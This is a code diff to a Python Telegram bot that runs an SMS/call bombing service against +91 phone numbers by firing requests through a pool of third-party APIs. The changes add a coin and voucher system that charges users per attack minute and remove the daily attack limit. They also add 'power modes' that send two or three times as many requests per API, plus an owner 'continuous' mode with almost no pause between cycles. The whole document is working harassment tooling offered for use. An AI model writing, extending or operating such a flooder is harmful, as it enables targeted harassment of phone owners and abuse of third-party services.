@@ -23,7 +23,6 @@ from telegram.ext import (
     CallbackQueryHandler,
 )
 
-# Import GitHub DB backup manager & bootstrapper from hosting.py
 import hosting
 
 load_dotenv()
@@ -36,11 +35,14 @@ ADMIN_ID = int(os.getenv("ADMIN_ID"))
 DB_NAME = os.getenv("DB_NAME", "stallion_premium.db")
 MAX_CONCURRENT_REQUESTS = int(os.getenv("MAX_CONCURRENT_REQUESTS", "50"))
 
-NORMAL_DURATION = 2           # Minutes for normal users
+NORMAL_DURATION = 2           # Minutes max for normal users
 PREMIUM_DURATION = 1440       # 24 Hours max for premium users
-NORMAL_DAILY_ATTACK_LIMIT = 3 # Max attacks per day for normal users
 REFERRAL_REWARD_HOURS = 1     # 1 hour premium per completed referral
 NORMAL_API_POWER_RATIO = 0.5  # 50% API power for normal users; 100% for premium
+
+# 🪙 COIN SYSTEM
+COIN_COST_PER_MINUTE = 5      # Normal users pay 5 coins per attack minute
+DAILY_GIFT_COINS = 20         # Once per calendar day per user
 
 # 🎨 LOGGING SETUP
 logging.basicConfig(
@@ -1274,6 +1276,44 @@ NEW_APIS = [
 
 ALL_APIS = OLD_APIS + NEW_APIS
 
+# ==========================================
+# ⚡ POWER MODES (VIP + Owner)
+# ==========================================
+POWER_MODES = {
+    "100": {
+        "label": "⚡ 100% Standard",
+        "mult": 1,
+        "no_sleep": False,
+        "vip_only": False,
+        "owner_only": False,
+    },
+    "200": {
+        "label": "⚡⚡ 200% Boosted",
+        "mult": 2,
+        "no_sleep": False,
+        "vip_only": True,
+        "owner_only": False,
+    },
+    "300": {
+        "label": "⚡⚡⚡ 300% Overdrive",
+        "mult": 3,
+        "no_sleep": False,
+        "vip_only": True,
+        "owner_only": False,
+    },
+    "max": {
+        "label": "🔥 OWNER MAX (Continuous)",
+        "mult": 3,
+        "no_sleep": True,
+        "vip_only": True,
+        "owner_only": True,
+    },
+}
+
+
+def generate_voucher_code() -> str:
+    return "".join(random.choices("ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789", k=10))
+
 
 # ==========================================
 # 💾 DATABASE MANAGER (Linked to GitHub Sync)
@@ -1286,9 +1326,9 @@ class Database:
         self.create_tables()
 
     def _commit_and_sync(self, reason: str, immediate: bool = False):
-        """Commits SQLite write; queues GitHub backup only for admin changes."""
+        """Commits SQLite write; queues GitHub backup for admin/sync-relevant changes."""
         self.conn.commit()
-        admin_prefixes = (
+        sync_prefixes = (
             "grant_premium:",
             "revoke_premium:",
             "ban_status:",
@@ -1296,8 +1336,14 @@ class Database:
             "unprotect_number:",
             "add_channel:",
             "remove_channel:",
+            "voucher_create:",
+            "voucher_delete:",
+            "voucher_redeem:",
+            "coin_add:",
+            "coin_deduct:",
+            "daily_gift:",
         )
-        if reason.startswith(admin_prefixes):
+        if reason.startswith(sync_prefixes):
             hosting.mark_admin_change(reason)
 
     def create_tables(self):
@@ -1315,6 +1361,8 @@ class Database:
                 total_attacks INTEGER DEFAULT 0,
                 daily_attacks INTEGER DEFAULT 0,
                 daily_attack_date TEXT,
+                coins INTEGER DEFAULT 0,
+                last_daily_gift TEXT,
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
@@ -1348,6 +1396,26 @@ class Database:
             )
         """)
 
+        cursor.execute("""
+            CREATE TABLE IF NOT EXISTS vouchers (
+                code TEXT PRIMARY KEY,
+                coins INTEGER NOT NULL,
+                uses_left INTEGER NOT NULL,
+                expiry_date TEXT,
+                created_by INTEGER,
+                created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+
+        cursor.execute("""
+            CREATE TABLE IF NOT EXISTS voucher_redemptions (
+                voucher_code TEXT NOT NULL,
+                user_id INTEGER NOT NULL,
+                redeemed_at DATETIME DEFAULT CURRENT_TIMESTAMP,
+                PRIMARY KEY (voucher_code, user_id)
+            )
+        """)
+
         self._ensure_columns()
         self.conn.commit()
 
@@ -1363,6 +1431,8 @@ class Database:
             "referral_count": "INTEGER DEFAULT 0",
             "daily_attacks": "INTEGER DEFAULT 0",
             "daily_attack_date": "TEXT",
+            "coins": "INTEGER DEFAULT 0",
+            "last_daily_gift": "TEXT",
         }
         for col, col_type in migrations.items():
             if col not in existing:
@@ -1374,7 +1444,6 @@ class Database:
             "INSERT INTO activity_logs (user_id, action, details) VALUES (?, ?, ?)",
             (user_id, action, details),
         )
-        # Note: avoid marking dirty on passive/noisy logs unless requested
         self.conn.commit()
         if immediate_sync:
             hosting.mark_admin_change(f"log:{action}")
@@ -1403,8 +1472,8 @@ class Database:
             cursor.execute(
                 """
                 INSERT INTO users (
-                    user_id, username, first_name, referred_by, daily_attacks, daily_attack_date
-                ) VALUES (?, ?, ?, ?, 0, ?)
+                    user_id, username, first_name, referred_by, daily_attacks, daily_attack_date, coins
+                ) VALUES (?, ?, ?, ?, 0, ?, 0)
                 """,
                 (user_id, username, first_name or "", valid_referrer, today_str),
             )
@@ -1463,6 +1532,8 @@ class Database:
         total_attacks = cursor.execute("SELECT COALESCE(SUM(total_attacks), 0) FROM users").fetchone()[0]
         protected_count = cursor.execute("SELECT COUNT(*) FROM protected_numbers").fetchone()[0]
         channels_count = cursor.execute("SELECT COUNT(*) FROM force_channels").fetchone()[0]
+        total_coins = cursor.execute("SELECT COALESCE(SUM(coins), 0) FROM users").fetchone()[0]
+        voucher_count = cursor.execute("SELECT COUNT(*) FROM vouchers").fetchone()[0]
 
         now_iso = datetime.now().isoformat()
         active_premium = cursor.execute(
@@ -1477,6 +1548,8 @@ class Database:
             "total_attacks": total_attacks,
             "protected_count": protected_count,
             "channels_count": channels_count,
+            "total_coins": total_coins,
+            "voucher_count": voucher_count,
         }
 
     @staticmethod
@@ -1546,6 +1619,154 @@ class Database:
         row = self.get_user(user_id)
         return bool(row and row["is_banned"] == 1)
 
+    # ==========================================
+    # 🪙 COINS
+    # ==========================================
+    def get_coins(self, user_id: int) -> int:
+        row = self.get_user(user_id)
+        if not row:
+            return 0
+        return int(row["coins"] or 0)
+
+    def add_coins(self, user_id: int, amount: int, reason: str = "coin_add") -> int:
+        cursor = self.conn.cursor()
+        cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
+        cursor.execute(
+            "UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
+            (amount, user_id),
+        )
+        self._commit_and_sync(f"{reason}:{user_id}:{amount}", immediate=True)
+        self.log_activity(user_id, "COINS_ADDED", f"+{amount} ({reason})")
+        return self.get_coins(user_id)
+
+    def deduct_coins(self, user_id: int, amount: int) -> bool:
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT coins FROM users WHERE user_id = ?", (user_id,))
+        row = cursor.fetchone()
+        if not row or int(row["coins"] or 0) < amount:
+            return False
+        cursor.execute(
+            "UPDATE users SET coins = coins - ? WHERE user_id = ? AND coins >= ?",
+            (amount, user_id, amount),
+        )
+        if cursor.rowcount == 0:
+            self.conn.rollback()
+            return False
+        self._commit_and_sync(f"coin_deduct:{user_id}:{amount}", immediate=True)
+        self.log_activity(user_id, "COINS_DEDUCTED", f"-{amount}")
+        return True
+
+    # ==========================================
+    # 🎁 DAILY GIFT
+    # ==========================================
+    def can_claim_daily_gift(self, user_id: int) -> bool:
+        row = self.get_user(user_id)
+        if not row:
+            return True
+        today = datetime.now().strftime("%Y-%m-%d")
+        return row["last_daily_gift"] != today
+
+    def claim_daily_gift(self, user_id: int, amount: int = DAILY_GIFT_COINS) -> int:
+        cursor = self.conn.cursor()
+        today = datetime.now().strftime("%Y-%m-%d")
+        cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
+        cursor.execute(
+            "UPDATE users SET coins = COALESCE(coins, 0) + ?, last_daily_gift = ? WHERE user_id = ?",
+            (amount, today, user_id),
+        )
+        self._commit_and_sync(f"daily_gift:{user_id}:{amount}", immediate=True)
+        self.log_activity(user_id, "DAILY_GIFT_CLAIMED", f"+{amount} coins")
+        return self.get_coins(user_id)
+
+    # ==========================================
+    # 🎟 VOUCHERS
+    # ==========================================
+    def create_voucher(self, coins: int, uses: int, expiry_date: str | None, admin_id: int) -> str | None:
+        cursor = self.conn.cursor()
+        for _ in range(10):
+            code = generate_voucher_code()
+            try:
+                cursor.execute(
+                    "INSERT INTO vouchers (code, coins, uses_left, expiry_date, created_by) VALUES (?, ?, ?, ?, ?)",
+                    (code, coins, uses, expiry_date, admin_id),
+                )
+                self._commit_and_sync(f"voucher_create:{code}:{coins}:{uses}", immediate=True)
+                self.log_activity(admin_id, "VOUCHER_CREATED", f"code={code} coins={coins} uses={uses}")
+                return code
+            except sqlite3.IntegrityError:
+                continue
+        return None
+
+    def get_voucher(self, code: str):
+        code = code.strip().upper()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM vouchers WHERE code = ?", (code,))
+        return cursor.fetchone()
+
+    def redeem_voucher(self, code: str, user_id: int) -> dict:
+        code = code.strip().upper()
+        cursor = self.conn.cursor()
+
+        cursor.execute("SELECT * FROM vouchers WHERE code = ?", (code,))
+        v = cursor.fetchone()
+        if not v:
+            return {"error": "not_found"}
+
+        if v["expiry_date"]:
+            try:
+                exp = datetime.fromisoformat(v["expiry_date"])
+                if exp < datetime.now():
+                    return {"error": "expired"}
+            except ValueError:
+                pass
+
+        if int(v["uses_left"] or 0) <= 0:
+            return {"error": "used_up"}
+
+        cursor.execute(
+            "SELECT 1 FROM voucher_redemptions WHERE voucher_code = ? AND user_id = ?",
+            (code, user_id),
+        )
+        if cursor.fetchone():
+            return {"error": "already_redeemed"}
+
+        cursor.execute(
+            "UPDATE vouchers SET uses_left = uses_left - 1 WHERE code = ? AND uses_left > 0",
+            (code,),
+        )
+        if cursor.rowcount == 0:
+            self.conn.rollback()
+            return {"error": "used_up"}
+
+        cursor.execute(
+            "INSERT INTO voucher_redemptions (voucher_code, user_id) VALUES (?, ?)",
+            (code, user_id),
+        )
+        cursor.execute(
+            "UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
+            (v["coins"], user_id),
+        )
+        self._commit_and_sync(f"voucher_redeem:{code}:{user_id}:{v['coins']}", immediate=True)
+        self.log_activity(user_id, "VOUCHER_REDEEMED", f"code={code} coins={v['coins']}")
+        return {"success": True, "coins": int(v["coins"])}
+
+    def delete_voucher(self, code: str) -> bool:
+        code = code.strip().upper()
+        cursor = self.conn.cursor()
+        cursor.execute("DELETE FROM vouchers WHERE code = ?", (code,))
+        deleted = cursor.rowcount > 0
+        if deleted:
+            self._commit_and_sync(f"voucher_delete:{code}", immediate=True)
+            self.log_activity(ADMIN_ID, "VOUCHER_DELETED", f"code={code}")
+        else:
+            self.conn.commit()
+        return deleted
+
+    def list_vouchers(self):
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM vouchers ORDER BY created_at DESC")
+        return cursor.fetchall()
+
     # Protected Numbers
     def protect_number(self, phone: str, admin_id: int, reason: str = "Protected by Admin"):
         cursor = self.conn.cursor()
@@ -1609,35 +1830,18 @@ class Database:
         cursor.execute("SELECT * FROM force_channels ORDER BY id ASC")
         return cursor.fetchall()
 
-    # Daily Quota & Attack Counters
-    def get_daily_attacks_used(self, user_id: int) -> int:
-        row = self.get_user(user_id)
-        if not row:
-            return 0
-        today_str = datetime.now().strftime("%Y-%m-%d")
-        if row["daily_attack_date"] != today_str:
-            cursor = self.conn.cursor()
-            cursor.execute(
-                "UPDATE users SET daily_attacks = 0, daily_attack_date = ? WHERE user_id = ?",
-                (today_str, user_id),
-            )
-            self.conn.commit()
-            return 0
-        return row["daily_attacks"] or 0
-
     def record_attack_start(self, user_id: int, phone: str, duration: int, mode_label: str):
         today_str = datetime.now().strftime("%Y-%m-%d")
-        current_daily = self.get_daily_attacks_used(user_id)
         cursor = self.conn.cursor()
         cursor.execute(
             """
             UPDATE users
             SET total_attacks = COALESCE(total_attacks, 0) + 1,
-                daily_attacks = ?,
+                daily_attacks = COALESCE(daily_attacks, 0) + 1,
                 daily_attack_date = ?
             WHERE user_id = ?
             """,
-            (current_daily + 1, today_str, user_id),
+            (today_str, user_id),
         )
         self._commit_and_sync(f"attack_start:{user_id}", immediate=False)
         self.log_activity(user_id, "ATTACK_STARTED", f"+91 {phone} | {duration}m | {mode_label}")
@@ -1713,7 +1917,7 @@ class STALLIONBomber:
 
         return url, method, headers, data
 
-    async def start_bombing(self, user_id: int, phone: str, duration: int):
+    async def start_bombing(self, user_id: int, phone: str, duration: int, power: str = "100"):
         if user_id in self.active_attacks:
             return "⚠️ An attack is already running. Use /stop first."
 
@@ -1722,22 +1926,46 @@ class STALLIONBomber:
             return f"🛡️ This number (+91 {phone}) is protected and cannot be targeted."
 
         is_prem = self.is_premium(user_id)
+        is_owner = self.is_admin(user_id)
+
         if not is_prem:
             if duration > NORMAL_DURATION:
                 duration = NORMAL_DURATION
-            used_today = self.db.get_daily_attacks_used(user_id)
-            if used_today >= NORMAL_DAILY_ATTACK_LIMIT:
-                return (
-                    f"🚫 Daily limit reached ({NORMAL_DAILY_ATTACK_LIMIT}/{NORMAL_DAILY_ATTACK_LIMIT} attacks today) "
-                    f"for Free accounts.\n"
-                    f"Upgrade to Premium for custom timers & unlimited daily runs!"
-                )
         else:
             if duration < 1 or duration > PREMIUM_DURATION:
-                return f"⚠️ Custom duration must be between 1 and {PREMIUM_DURATION} minutes."
+                return f"⚠️ Duration must be between 1 and {PREMIUM_DURATION} minutes."
+
+        # Validate power for tier
+        if power not in POWER_MODES:
+            power = "100"
+        if POWER_MODES[power].get("owner_only") and not is_owner:
+            power = "100"
+        if POWER_MODES[power].get("vip_only") and not is_prem:
+            power = "100"
+
+        # Coin check + deduction (normal users only)
+        coin_cost = 0
+        if not is_prem:
+            coin_cost = duration * COIN_COST_PER_MINUTE
+            if self.db.get_coins(user_id) < coin_cost:
+                have = self.db.get_coins(user_id)
+                return (
+                    f"❌ <b>Insufficient coins!</b>\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"⏱ Duration: <b>{duration} min</b>\n"
+                    f"💵 Cost: <b>{coin_cost} coins</b> ({COIN_COST_PER_MINUTE}/min)\n"
+                    f"💰 You have: <b>{have} coins</b>\n"
+                    f"📊 Need: <b>{coin_cost - have} more</b>\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"Earn coins via 🎁 Daily Gift or 🎟 Vouchers.\n"
+                    f"Or upgrade to 💎 Premium for FREE attacks."
+                )
+            if not self.db.deduct_coins(user_id, coin_cost):
+                return "❌ Failed to deduct coins. Try again."
 
         api_pool = self.get_api_pool_for_user(user_id)
-        power_label = "100% Full Power ⚡" if is_prem else "50% Standard Power ⚖️"
+        power_cfg = POWER_MODES[power]
+        power_label = power_cfg["label"]
 
         attack_id = f"atk_{int(time.time())}"
         self.active_attacks[user_id] = {
@@ -1748,18 +1976,29 @@ class STALLIONBomber:
             "failed": 0,
             "id": attack_id,
             "api_count": len(api_pool),
+            "power": power,
+            "power_mult": power_cfg["mult"],
         }
 
         self.db.record_attack_start(user_id, phone, duration, power_label)
-        asyncio.create_task(self._bomb_worker(user_id, phone, duration, api_pool))
+        asyncio.create_task(
+            self._bomb_worker(user_id, phone, duration, api_pool, power_cfg["mult"], power_cfg["no_sleep"])
+        )
+
+        cost_line = (
+            f"💰 <b>Cost:</b> {coin_cost} coins (Balance: {self.db.get_coins(user_id)})\n"
+            if not is_prem
+            else "💰 <b>Cost:</b> FREE (Premium)\n"
+        )
 
         return (
             "🚀 <b>ATTACK LAUNCHED</b>\n"
             "━━━━━━━━━━━━━━━━━━━━\n"
             f"🎯 <b>Target:</b> +91 <code>{phone}</code>\n"
             f"⏱ <b>Duration:</b> {duration} min(s)\n"
-            f"⚙️ <b>Power Mode:</b> {power_label}\n"
-            f"🔌 <b>Active APIs:</b> {len(api_pool)} / {len(ALL_APIS)}\n"
+            f"⚡ <b>Power:</b> {power_label}\n"
+            f"🔌 <b>APIs:</b> {len(api_pool)} / {len(ALL_APIS)}\n"
+            f"{cost_line}"
             "━━━━━━━━━━━━━━━━━━━━\n"
             "Use /stop at any time to cancel."
         )
@@ -1783,7 +2022,15 @@ class STALLIONBomber:
             )
         return "ℹ️ You do not have an active attack running."
 
-    async def _bomb_worker(self, user_id: int, phone: str, duration: int, api_pool: list):
+    async def _bomb_worker(
+        self,
+        user_id: int,
+        phone: str,
+        duration: int,
+        api_pool: list,
+        power_mult: int = 1,
+        no_sleep: bool = False,
+    ):
         end_time = time.time() + (duration * 60)
         semaphore = asyncio.Semaphore(MAX_CONCURRENT_REQUESTS)
 
@@ -1802,17 +2049,22 @@ class STALLIONBomber:
                     for api in api_pool:
                         if not self.active_attacks.get(user_id, {}).get("running"):
                             break
-                        try:
-                            url, method, headers, data = self._prepare_request(api, phone, duration)
-                            tasks.append(
-                                self._send_safe_request(semaphore, session, url, method, headers, data, user_id)
-                            )
-                        except Exception as e:
-                            logger.debug("Skipping API %s: %s", api.get("name", "unknown"), e)
+                        for _ in range(max(1, int(power_mult))):
+                            try:
+                                url, method, headers, data = self._prepare_request(api, phone, duration)
+                                tasks.append(
+                                    self._send_safe_request(semaphore, session, url, method, headers, data, user_id)
+                                )
+                            except Exception as e:
+                                logger.debug("Skipping API %s: %s", api.get("name", "unknown"), e)
 
                     if tasks:
                         await asyncio.gather(*tasks)
-                    await asyncio.sleep(1.5)
+
+                    if no_sleep:
+                        await asyncio.sleep(0.05)
+                    else:
+                        await asyncio.sleep(1.5)
         finally:
             if user_id in self.active_attacks:
                 finished = self.active_attacks.pop(user_id)
@@ -1864,7 +2116,8 @@ bomber = STALLIONBomber()
 def main_reply_keyboard(user_id: int) -> ReplyKeyboardMarkup:
     rows = [
         [KeyboardButton("🚀 Launch Attack"), KeyboardButton("🛑 Stop Attack")],
-        [KeyboardButton("💎 Premium Plans"), KeyboardButton("👤 Account & Referrals")],
+        [KeyboardButton("💎 Premium Plans"), KeyboardButton("💼 Wallet & Coins")],
+        [KeyboardButton("👤 Account & Referrals")],
     ]
     if bomber.is_admin(user_id):
         rows.append([KeyboardButton("🛠 Admin Panel")])
@@ -1878,7 +2131,10 @@ def main_inline_keyboard(user_id: int) -> InlineKeyboardMarkup:
             InlineKeyboardButton("💎 Premium Plans", callback_data="menu_premium"),
         ],
         [
+            InlineKeyboardButton("💼 Wallet & Coins", callback_data="menu_wallet"),
             InlineKeyboardButton("👤 My Account", callback_data="menu_account"),
+        ],
+        [
             InlineKeyboardButton("🎁 Referral Link", callback_data="menu_referral"),
         ],
     ]
@@ -1955,30 +2211,31 @@ def format_account_text(user) -> str:
     is_prem = bomber.is_premium(uid)
     expiry = bomber.db.get_premium_expiry(uid)
     row = bomber.db.get_user(uid)
-    used_today = bomber.db.get_daily_attacks_used(uid)
+    coins = bomber.db.get_coins(uid)
     ref_count = row["referral_count"] if row else 0
     total_attacks = row["total_attacks"] if row else 0
 
     if bomber.is_admin(uid):
         tier_label = "👑 Admin (Unlimited)"
-        quota_label = "Unlimited"
-        power_label = "100% Full Power"
+        attack_label = "Unlimited timer | FREE"
+        power_label = "100% Full API Pool"
     elif is_prem and expiry:
         tier_label = f"💎 Premium (Expires {expiry.strftime('%Y-%m-%d %H:%M')})"
-        quota_label = f"Custom Timer (up to {PREMIUM_DURATION} min)"
-        power_label = "100% Full Power"
+        attack_label = f"Custom Timer up to {PREMIUM_DURATION} min | FREE attacks"
+        power_label = "100% Full API Pool"
     else:
         tier_label = "🆓 Free / Normal"
-        quota_label = f"{used_today}/{NORMAL_DAILY_ATTACK_LIMIT} today ({NORMAL_DURATION} min max)"
-        power_label = "50% Standard Power"
+        attack_label = f"{NORMAL_DURATION} min max | {COIN_COST_PER_MINUTE} coins/min"
+        power_label = "50% Standard API Pool"
 
     return (
         "👤 <b>ACCOUNT OVERVIEW</b>\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         f"🆔 <b>User ID:</b> <code>{uid}</code>\n"
         f"🏷 <b>Plan:</b> {tier_label}\n"
+        f"💰 <b>Coins:</b> {coins}\n"
         f"⚡ <b>API Power:</b> {power_label}\n"
-        f"📊 <b>Daily Quota:</b> {quota_label}\n"
+        f"📊 <b>Attack Mode:</b> {attack_label}\n"
         f"🎯 <b>Total Attacks:</b> {total_attacks}\n"
         f"🎁 <b>Completed Referrals:</b> {ref_count}\n"
         "━━━━━━━━━━━━━━━━━━━━"
@@ -1995,11 +2252,12 @@ def format_premium_plans_text() -> str:
     lines.extend([
         "━━━━━━━━━━━━━━━━━━━━",
         "✨ <b>What You Unlock:</b>",
-        f"• Custom attack timer up to {PREMIUM_DURATION} minutes",
+        f"• Custom attack timer up to {PREMIUM_DURATION} min",
         "• 100% full API power (vs 50% on Free)",
-        "• No 3-attack/day limit",
+        "• 🆓 FREE attacks (no coin cost)",
+        "• ⚡ 200% / ⚡⚡ 300% power multipliers",
         "",
-        f"💡 <i>Tip: Invite 1 friend via your referral link to earn {REFERRAL_REWARD_HOURS} hour of Premium free!</i>",
+        f"💡 <i>Tip: Invite 1 friend via your referral link to earn {REFERRAL_REWARD_HOURS}h of Premium free!</i>",
         f"📩 Contact Admin via BOT Bio to activate a plan.",
     ])
     return "\n".join(lines)
@@ -2040,11 +2298,13 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
     bomber.user_states.pop(user.id, None)
 
+    coins = bomber.db.get_coins(user.id)
     welcome_text = (
         f"👋 Welcome, <b>{user.first_name or 'User'}</b>!\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "⚡ Fast, clean, and structured control panel.\n"
         f"🔌 Loaded APIs: <b>{len(ALL_APIS)}</b>\n"
+        f"💰 Your Coins: <b>{coins}</b>\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "Choose an action below:"
     )
@@ -2085,21 +2345,66 @@ async def show_attack_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
         ]
         text = (
             "🚀 <b>LAUNCH ATTACK (PREMIUM MODE)</b>\n"
-            "Select a preset duration or enter a custom timer in minutes:"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "Select a preset duration or enter a custom timer in minutes.\n"
+            "Next: choose your ⚡ power multiplier (100 / 200 / 300%)"
         )
     else:
-        used = bomber.db.get_daily_attacks_used(user_id)
+        coins = bomber.db.get_coins(user_id)
+        cost = NORMAL_DURATION * COIN_COST_PER_MINUTE
         rows = [
-            [InlineKeyboardButton(f"⏱ {NORMAL_DURATION} Min (Free)", callback_data=f"dur_{NORMAL_DURATION}")],
+            [
+                InlineKeyboardButton(
+                    f"⏱ {NORMAL_DURATION} Min ({cost} coins)",
+                    callback_data=f"dur_{NORMAL_DURATION}",
+                )
+            ],
+            [InlineKeyboardButton("💼 Earn Coins", callback_data="menu_wallet")],
             [InlineKeyboardButton("💎 Upgrade for Custom Timer", callback_data="menu_premium")],
             [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
         ]
         text = (
             "🚀 <b>LAUNCH ATTACK (FREE MODE)</b>\n"
-            f"• Max Duration: <b>{NORMAL_DURATION} minutes</b>\n"
-            f"• Daily Quota: <b>{used}/{NORMAL_DAILY_ATTACK_LIMIT}</b> used today\n"
-            "• API Power: <b>50%</b>"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            f"⏱ Max Duration: <b>{NORMAL_DURATION} minutes</b>\n"
+            f"💵 Attack Cost: <b>{cost} coins</b> ({COIN_COST_PER_MINUTE}/min)\n"
+            f"💰 Your Balance: <b>{coins} coins</b>\n"
+            f"⚡ API Power: <b>50%</b>\n"
+            "━━━━━━━━━━━━━━━━━━━━"
         )
+
+    markup = InlineKeyboardMarkup(rows)
+    if update.callback_query:
+        await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+    else:
+        await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
+
+
+async def show_power_menu(update: Update, context: ContextTypes.DEFAULT_TYPE, duration: int):
+    user_id = update.effective_user.id
+    is_owner = bomber.is_admin(user_id)
+
+    rows = [
+        [InlineKeyboardButton("⚡ 100% Standard", callback_data="power_100")],
+        [InlineKeyboardButton("⚡⚡ 200% Boosted", callback_data="power_200")],
+        [InlineKeyboardButton("⚡⚡⚡ 300% Overdrive", callback_data="power_300")],
+    ]
+    if is_owner:
+        rows.append([InlineKeyboardButton("🔥 OWNER MAX (Continuous)", callback_data="power_max")])
+    rows.append([InlineKeyboardButton("⬅️ Back", callback_data="menu_attack")])
+
+    text = (
+        "⚡ <b>SELECT POWER MODE</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"⏱ <b>Duration:</b> {duration} minutes\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "• <b>100%</b> — Standard rate (1× per API/cycle)\n"
+        "• <b>200%</b> — 2× requests per API/cycle\n"
+        "• <b>300%</b> — 3× requests per API/cycle\n"
+    )
+    if is_owner:
+        text += "• <b>🔥 OWNER MAX</b> — 3× + continuous (no sleep between cycles)\n"
+    text += "\n<i>All premium modes fire the full API pool.</i>"
 
     markup = InlineKeyboardMarkup(rows)
     if update.callback_query:
@@ -2123,7 +2428,7 @@ async def show_premium_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 callback_data="pkg_365",
             )
         ],
-        [InlineKeyboardButton("🎁 Earn Free 1h via Referral", callback_data="menu_referral")],
+        [InlineKeyboardButton("🎁 Earn Free Premium via Referral", callback_data="menu_referral")],
         [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
     ]
     text = format_premium_plans_text()
@@ -2169,11 +2474,55 @@ async def show_account_info(update: Update, context: ContextTypes.DEFAULT_TYPE):
     text = format_account_text(user)
     markup = InlineKeyboardMarkup([
         [
+            InlineKeyboardButton("💼 Wallet", callback_data="menu_wallet"),
             InlineKeyboardButton("💎 Plans", callback_data="menu_premium"),
+        ],
+        [
             InlineKeyboardButton("🎁 Referrals", callback_data="menu_referral"),
         ],
         [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
     ])
+
+    if update.callback_query:
+        await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+    else:
+        await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
+
+
+async def show_wallet_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user = update.effective_user
+    if not await ensure_user_allowed(update, context):
+        return
+
+    user_id = user.id
+    coins = bomber.db.get_coins(user_id)
+    can_gift = bomber.db.can_claim_daily_gift(user_id)
+    gift_status = "✅ Available" if can_gift else "⏳ Claimed today"
+    is_prem = bomber.is_premium(user_id)
+
+    cost_line = (
+        "• 💎 Premium: attacks are <b>FREE</b>\n"
+        if is_prem
+        else f"• 🆓 Normal: <b>{COIN_COST_PER_MINUTE} coins/minute</b>\n"
+    )
+
+    text = (
+        "💼 <b>WALLET & COINS</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"💰 <b>Balance:</b> {coins} coins\n"
+        f"🎁 <b>Daily Gift:</b> {gift_status} (+{DAILY_GIFT_COINS} coins)\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"{cost_line}"
+        "• 🎟 Redeem vouchers from admin to earn coins\n"
+        "━━━━━━━━━━━━━━━━━━━━"
+    )
+
+    rows = [
+        [InlineKeyboardButton(f"🎁 Claim Daily Gift (+{DAILY_GIFT_COINS})", callback_data="wallet_daily_gift")],
+        [InlineKeyboardButton("🎟 Redeem Voucher", callback_data="wallet_redeem_voucher")],
+        [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
+    ]
+    markup = InlineKeyboardMarkup(rows)
 
     if update.callback_query:
         await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
@@ -2186,6 +2535,44 @@ async def stop_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     msg = await bomber.stop_bombing(update.effective_user.id)
     await update.message.reply_text(msg, parse_mode="HTML")
+
+
+async def redeem_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not await ensure_user_allowed(update, context):
+        return
+    if not context.args:
+        await update.message.reply_text(
+            "Usage: <code>/redeem &lt;voucher_code&gt;</code>",
+            parse_mode="HTML",
+        )
+        return
+
+    code = context.args[0].strip().upper()
+    result = bomber.db.redeem_voucher(code, update.effective_user.id)
+
+    if "error" in result:
+        error_msgs = {
+            "not_found": "❌ Voucher code not found.",
+            "expired": "❌ This voucher has expired.",
+            "used_up": "❌ This voucher has been fully used up.",
+            "already_redeemed": "❌ You've already redeemed this voucher.",
+        }
+        await update.message.reply_text(error_msgs.get(result["error"], "❌ Invalid voucher."))
+        return
+
+    new_bal = bomber.db.get_coins(update.effective_user.id)
+    await update.message.reply_text(
+        f"✅ <b>Voucher Redeemed!</b>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"🎟 Code: <code>{code}</code>\n"
+        f"🪙 Added: <b>+{result['coins']} coins</b>\n"
+        f"💰 New Balance: <b>{new_bal} coins</b>",
+        parse_mode="HTML",
+    )
+
+
+async def wallet_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    await show_wallet_menu(update, context)
 
 
 # ==========================================
@@ -2204,6 +2591,10 @@ def admin_panel_markup() -> InlineKeyboardMarkup:
         [
             InlineKeyboardButton("📢 Force Channels", callback_data="adm_channels_menu"),
             InlineKeyboardButton("📣 Broadcast", callback_data="adm_broadcast"),
+        ],
+        [
+            InlineKeyboardButton("🎟 Voucher Manager", callback_data="adm_vouchers"),
+            InlineKeyboardButton("🪙 Give Coins", callback_data="adm_give_coins"),
         ],
         [
             InlineKeyboardButton("☁️ Backup DB Now", callback_data="adm_backup_now"),
@@ -2226,6 +2617,7 @@ async def open_admin_panel(update: Update, context: ContextTypes.DEFAULT_TYPE):
